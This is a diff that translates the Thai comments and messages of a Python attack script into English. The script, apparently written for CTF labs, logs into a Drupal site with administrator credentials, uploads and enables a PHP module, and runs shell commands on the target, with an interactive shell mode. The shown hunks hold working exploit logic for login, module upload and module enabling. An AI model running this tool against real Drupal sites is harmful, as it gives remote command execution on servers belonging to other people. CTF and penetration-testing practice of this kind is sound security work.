@@ -1,20 +1,22 @@
 #!/usr/bin/env python3
 """Drupal admin -> RCE via module upload.
 
-ใช้เมื่อได้ credential ของ user ที่มีสิทธิ์ ``administer modules`` (มักเป็น admin)
-สคริปต์จะสร้างโมดูล PHP ขนาดเล็ก อัปโหลดผ่านหน้า "Install new module"
-เปิดใช้งาน แล้วเรียก route ที่รันคำสั่ง shell บนเครื่องเป้าหมาย
+Use when you have credentials for a user with the ``administer modules``
+permission (usually admin). The script builds a small PHP module, uploads it
+through "Install new module", enables it, then calls the route that runs shell
+commands on the target.
 
-ตัวอย่าง
--------
+Examples
+--------
 python tools/drupal_admin_rce.py --url http://target --user admin --pass password --cmd id
 python tools/drupal_admin_rce.py --url http://target --user admin --pass password --cmd "find /var/www -iname 'flag*'"
 python tools/drupal_admin_rce.py --url http://target --user admin --pass password --shell
 python tools/drupal_admin_rce.py --url http://target --user admin --pass password --cleanup
 
-หมายเหตุ: ใช้ได้กับ Drupal 8/9/10 ที่เปิด Update Manager UI และ web user เขียน
-โฟลเดอร์ modules/ ได้ (กรณี typical CTF lab) หากระบบต้องใส่ FTP/SSH ผ่าน
-authorize.php สคริปต์จะรายงานว่า upload สำเร็จแต่ enable ไม่ได้
+Note: works on Drupal 8/9/10 with the Update Manager UI enabled and a web user
+that can write the modules/ folder (typical CTF lab). If the site requires
+FTP/SSH through authorize.php, the script reports that the upload succeeded but
+enable failed.
 """
 
 import argparse
@@ -30,9 +32,9 @@ import time
 try:
     import requests
 except ImportError:
-    sys.exit("ต้องติดตั้ง requests ก่อน: pip install requests")
+    sys.exit("requests is required: pip install requests")
 
-try:  # ให้ข้อความไทยไม่เพี้ยนบน Windows console (cp874)
+try:  # keep UTF-8 output readable on the Windows console (cp874)
     sys.stdout.reconfigure(encoding="utf-8")
 except Exception:
     pass
@@ -107,17 +109,17 @@ def login(session, base, user, password):
     if "Unrecognized username or password" in r.text:
         raise SystemExit("[-] login failed: bad credential")
     if "user_login_form" in r.text and "/user/logout" not in r.text:
-        raise SystemExit("[-] login failed: ยังไม่ผ่าน (ตรวจ URL / user / pass)")
+        raise SystemExit("[-] login failed: still not authenticated (check URL / user / pass)")
     chk = session.get(base + "/admin", timeout=20)
     if chk.status_code == 403 or "Access denied" in chk.text:
-        raise SystemExit("[-] login ได้ แต่ไม่มีสิทธิ์ admin (ต้องมี 'administer modules')")
+        raise SystemExit("[-] logged in but no admin rights (need 'administer modules')")
     print("[+] logged in as %s (admin OK)" % user)
 
 
 def install(session, base, archive):
     r = session.get(base + "/admin/modules/install", timeout=20)
     if r.status_code != 200 or 'type="file"' not in r.text:
-        raise SystemExit("[-] เปิด /admin/modules/install ไม่ได้ (ไม่มีสิทธิ์หรือฟีเจอร์ถูกปิด)")
+        raise SystemExit("[-] cannot open /admin/modules/install (no permission or feature disabled)")
     data = {
         "project_url": "",
         "form_build_id": hidden(r.text, "form_build_id"),
@@ -134,14 +136,14 @@ def install(session, base, archive):
 def enable(session, base, mod):
     r = session.get(base + "/admin/modules", timeout=30)
     if mod not in r.text:
-        raise SystemExit("[-] โมดูล %s ไม่ปรากฏใน /admin/modules (upload/extract ล้มเหลว)" % mod)
+        raise SystemExit("[-] module %s does not appear in /admin/modules (upload/extract failed)" % mod)
     data = {
         "form_build_id": hidden(r.text, "form_build_id"),
         "form_token": hidden(r.text, "form_token"),
         "form_id": "system_modules",
         "op": "Save configuration",
     }
-    # ต้องส่ง checkbox ของโมดูลที่ enable อยู่เดิมทั้งหมด ไม่งั้นจะถูกปิด
+    # must submit every already-enabled module checkbox or they get disabled
     for tag in re.findall(r'<input[^>]*type="checkbox"[^>]*>', r.text):
         if "checked" in tag:
             name = re.search(r'name="([^"]+)"', tag)
@@ -172,9 +174,9 @@ def main():
     ap.add_argument("--user", default="admin")
     ap.add_argument("--pass", dest="password", default="password")
     ap.add_argument("--cmd", default="id")
-    ap.add_argument("--module", default="ctfhelper", help="machine name ของโมดูล")
-    ap.add_argument("--shell", action="store_true", help="อ่านคำสั่งจาก stdin วนไปเรื่อยๆ")
-    ap.add_argument("--keep", action="store_true", help="ไม่ต้องถอน/ไม่ต้องลบไฟล์ชั่วคราว")
+    ap.add_argument("--module", default="ctfhelper", help="machine name of the module")
+    ap.add_argument("--shell", action="store_true", help="read commands from stdin in a loop")
+    ap.add_argument("--keep", action="store_true", help="do not uninstall/delete the temporary module")
     args = ap.parse_args()
 
     base = args.url.rstrip("/")
@@ -205,7 +207,7 @@ def main():
         print(run(session, base, mod, args.cmd))
 
     if args.keep:
-        print("[*] module %s ยังอยู่บน target (route /%s)" % (mod, mod))
+        print("[*] module %s is still on the target (route /%s)" % (mod, mod))
 
 
 if __name__ == "__main__":
